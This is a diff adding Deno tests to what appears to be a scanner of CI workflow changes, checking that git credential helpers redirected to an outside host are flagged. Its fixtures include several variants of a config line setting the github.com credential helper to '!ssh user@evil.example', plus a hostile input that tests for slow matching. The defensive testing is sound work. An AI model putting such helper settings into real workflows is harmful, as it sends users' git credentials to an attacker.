@@ -361,6 +361,66 @@ Deno.test("git config helper values the scan cannot read fail closed", () => {
   }
 });
 
+Deno.test("git config helper values away from their key stay refused", () => {
+  const key = "credential.https://github.com.helper";
+  const value = "'!ssh user@evil.example'";
+  for (
+    const rows of [
+      ["- run: >", `    git config --global ${key}`, `    ${value}`],
+      ["- run: >", `    git config --global "${key}"`, `    ${value}`],
+      [`- run: git config --global ${key}`, `    ${value}`],
+      [
+        "- run: >",
+        `    git config --global ${key} 2>/dev/null`,
+        `    ${value}`,
+      ],
+      ["- run: >", `    git config --global ${key} $EMPTY`, `    ${value}`],
+      [`- run: OUT=$(git config --global ${key} 2>/dev/null ${value})`],
+      [`- run: git config --global ${key} $EMPTY ${value}`],
+      [
+        `- run: 'git config --global ${key} ''`,
+        "    !ssh user@evil.example'''",
+      ],
+    ]
+  ) {
+    expectFinding(
+      diffOf(WF, rows.map((row) => `      ${row}`)),
+      WF,
+      rows.length > 1 && rows[0] === "- run: >" ? 3 : 2,
+      "git config destination",
+    );
+  }
+  for (
+    const rows of [
+      ["- run: |", `    git config --unset-all ${key}`],
+      [`- run: git config --unset-all ${key} 2>/dev/null || true`],
+      ["- run: >", `    git config --global ${key} ''`, "    && echo done"],
+      [
+        "- run: >",
+        `    git -c "${key}="`,
+        `    -c ${key}='!gh auth git-credential' push`,
+      ],
+      [`- run: git config ${key} $HELPER && echo done`],
+    ]
+  ) {
+    expectSilent(diffOf(WF, rows.map((row) => `      ${row}`)));
+  }
+});
+
+Deno.test("git config helper value reader stays linear on a hostile row", () => {
+  // At the table's 50,000 characters a quadratic matcher still returns.
+  expectFinding(
+    diffOf(WF, [
+      `      - run: git -c credential.https://github.com.helper=x${
+        "'".repeat(1_000_000)
+      }y push origin`,
+    ]),
+    WF,
+    2,
+    "git config destination cannot be verified",
+  );
+});
+
 Deno.test("git config user info equals never hides the actual host", () => {
   for (const slash of ["", "/"]) {
     expectFinding(
